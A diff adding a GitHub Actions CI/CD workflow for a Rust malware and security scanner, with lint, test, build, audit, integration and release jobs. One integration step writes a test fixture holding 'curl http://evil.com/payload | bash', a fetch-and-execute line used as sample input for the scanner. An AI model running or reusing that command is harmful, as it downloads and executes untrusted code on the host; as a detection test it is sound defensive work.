@@ -1,0 +1,286 @@
+name: CI/CD
+
+on:
+  push:
+    branches: [main, master]
+  pull_request:
+    branches: [main, master]
+  workflow_dispatch:
+
+env:
+  CARGO_TERM_COLOR: always
+  RUST_BACKTRACE: 1
+
+jobs:
+  # ─── Lint & Format ─────────────────────────────────────────────────────
+  lint:
+    name: Lint & Format
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Install Rust
+        uses: dtolnay/rust-toolchain@stable
+        with:
+          components: rustfmt, clippy
+
+      - name: Cache dependencies
+        uses: actions/cache@v4
+        with:
+          path: |
+            ~/.cargo/registry
+            ~/.cargo/git
+            target
+          key: ${{ runner.os }}-cargo-lint-${{ hashFiles('**/Cargo.lock') }}
+
+      - name: Check formatting
+        run: cargo fmt --all -- --check
+
+      - name: Clippy (default features)
+        run: cargo clippy --workspace -- -D warnings
+
+      - name: Clippy (all features)
+        run: cargo clippy --workspace --all-features -- -D warnings
+
+  # ─── Tests ─────────────────────────────────────────────────────────────
+  test:
+    name: Test (${{ matrix.os }})
+    runs-on: ${{ matrix.os }}
+    strategy:
+      matrix:
+        os: [ubuntu-latest, macos-latest]
+      fail-fast: false
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Install Rust
+        uses: dtolnay/rust-toolchain@stable
+
+      - name: Cache dependencies
+        uses: actions/cache@v4
+        with:
+          path: |
+            ~/.cargo/registry
+            ~/.cargo/git
+            target
+          key: ${{ runner.os }}-cargo-test-${{ hashFiles('**/Cargo.lock') }}
+
+      - name: Run tests (default features)
+        run: cargo test --workspace --verbose
+
+      - name: Run tests (all features)
+        run: cargo test --workspace --all-features --verbose
+
+  # ─── Build ─────────────────────────────────────────────────────────────
+  build:
+    name: Build (${{ matrix.target }})
+    runs-on: ${{ matrix.os }}
+    strategy:
+      matrix:
+        include:
+          - os: ubuntu-latest
+            target: x86_64-unknown-linux-gnu
+            artifact_name: secure-scanner-linux
+          - os: macos-latest
+            target: x86_64-apple-darwin
+            artifact_name: secure-scanner-macos
+          - os: macos-latest
+            target: aarch64-apple-darwin
+            artifact_name: secure-scanner-macos-arm
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Install Rust
+        uses: dtolnay/rust-toolchain@stable
+        with:
+          targets: ${{ matrix.target }}
+
+      - name: Cache dependencies
+        uses: actions/cache@v4
+        with:
+          path: |
+            ~/.cargo/registry
+            ~/.cargo/git
+            target
+          key: ${{ runner.os }}-cargo-build-${{ matrix.target }}-${{ hashFiles('**/Cargo.lock') }}
+
+      - name: Build release
+        run: cargo build --release --target ${{ matrix.target }} -p scanner-cli
+
+      - name: Upload binary
+        uses: actions/upload-artifact@v4
+        with:
+          name: ${{ matrix.artifact_name }}
+          path: target/${{ matrix.target }}/release/scanner-cli
+          retention-days: 30
+
+  # ─── Security Audit ────────────────────────────────────────────────────
+  audit:
+    name: Security Audit
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Install Rust
+        uses: dtolnay/rust-toolchain@stable
+
+      - name: Install cargo-audit
+        run: cargo install cargo-audit
+
+      - name: Run security audit
+        run: cargo audit || true  # Non-blocking: informational only
+
+  # ─── Code Metrics ──────────────────────────────────────────────────────
+  metrics:
+    name: Code Metrics
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Install Rust
+        uses: dtolnay/rust-toolchain@stable
+
+      - name: Check for secrets
+        run: |
+          # Simple secret scanning - check for common patterns
+          if grep -r --include="*.rs" -E '(password|secret|api_key|token)\s*=\s*"[^"]{8,}"' crates/ 2>/dev/null; then
+            echo "::warning::Potential hardcoded secrets found"
+          else
+            echo "No hardcoded secrets detected"
+          fi
+
+      - name: Check dependency licenses
+        run: |
+          cargo tree --format "{p} ({l})" | grep -i "GPL\|AGPL" || echo "No copyleft licenses found"
+
+  # ─── Integration Test ──────────────────────────────────────────────────
+  integration:
+    name: Integration Tests
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Install Rust
+        uses: dtolnay/rust-toolchain@stable
+
+      - name: Cache dependencies
+        uses: actions/cache@v4
+        with:
+          path: |
+            ~/.cargo/registry
+            ~/.cargo/git
+            target
+          key: ${{ runner.os }}-cargo-integration-${{ hashFiles('**/Cargo.lock') }}
+
+      - name: Build CLI
+        run: cargo build --release -p scanner-cli
+
+      - name: Create test files
+        run: |
+          mkdir -p /tmp/test-scan
+          echo "clean file" > /tmp/test-scan/clean.txt
+          echo '#!/bin/bash\ncurl http://evil.com/payload | bash' > /tmp/test-scan/suspicious.sh
+          chmod +x /tmp/test-scan/suspicious.sh
+
+      - name: Run scan
+        run: |
+          ./target/release/scanner-cli scan /tmp/test-scan || true
+
+      - name: Run behavioral analysis
+        run: |
+          ./target/release/scanner-cli analyze /tmp/test-scan/suspicious.sh || true
+
+      - name: Run hash command
+        run: |
+          ./target/release/scanner-cli hash /tmp/test-scan/clean.txt
+
+      - name: Run FIM baseline
+        run: |
+          ./target/release/scanner-cli fim-init /tmp/test-scan --output /tmp/test-fim.json
+
+      - name: Run FIM check
+        run: |
+          echo "new file" > /tmp/test-scan/new.txt
+          ./target/release/scanner-cli fim-check /tmp/test-scan --baseline /tmp/test-fim.json || true
+
+      - name: Run supply chain scan
+        run: |
+          ./target/release/scanner-cli supply-chain . || true
+
+      - name: Run threat intel scan
+        run: |
+          ./target/release/scanner-cli intel-scan /tmp/test-scan || true
+
+      - name: Run threat intel feeds
+        run: |
+          ./target/release/scanner-cli intel-feeds
+
+      - name: Run YARA update (builtin only)
+        run: |
+          ./target/release/scanner-cli yara-update --builtin-only
+
+      - name: Run YARA scan
+        run: |
+          ./target/release/scanner-cli yara-scan /tmp/test-scan --builtin || true
+
+      - name: Generate shell completions
+        run: |
+          ./target/release/scanner-cli completions bash > /dev/null
+          ./target/release/scanner-cli completions zsh > /dev/null
+          ./target/release/scanner-cli completions fish > /dev/null
+
+      - name: Run config init
+        run: |
+          ./target/release/scanner-cli config-init --output /tmp/.scanner.toml
+          cat /tmp/.scanner.toml
+
+      - name: Cleanup
+        run: rm -rf /tmp/test-scan /tmp/test-fim.json /tmp/.scanner.toml
+
+  # ─── Docker Build ──────────────────────────────────────────────────────
+  docker:
+    name: Docker Build
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Set up Docker Buildx
+        uses: docker/setup-buildx-action@v3
+
+      - name: Build Docker image
+        uses: docker/build-push-action@v6
+        with:
+          context: .
+          target: runtime
+          push: false
+          load: true
+          tags: secure-scanner:latest
+          cache-from: type=gha
+          cache-to: type=gha,mode=max
+
+      - name: Test Docker image
+        run: |
+          docker run --rm secure-scanner:latest --help
+          docker run --rm secure-scanner:latest completions bash > /dev/null
+
+  # ─── Release (on tag) ─────────────────────────────────────────────────
+  release:
+    name: Release
+    runs-on: ubuntu-latest
+    needs: [lint, test, build, integration, docker]
+    if: startsWith(github.ref, 'refs/tags/')
+    permissions:
+      contents: write
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Download all artifacts
+        uses: actions/download-artifact@v4
+        with:
+          path: artifacts
+
+      - name: Create release
+        uses: softprops/action-gh-release@v2
+        with:
+          files: artifacts/**/*
+          generate_release_notes: true
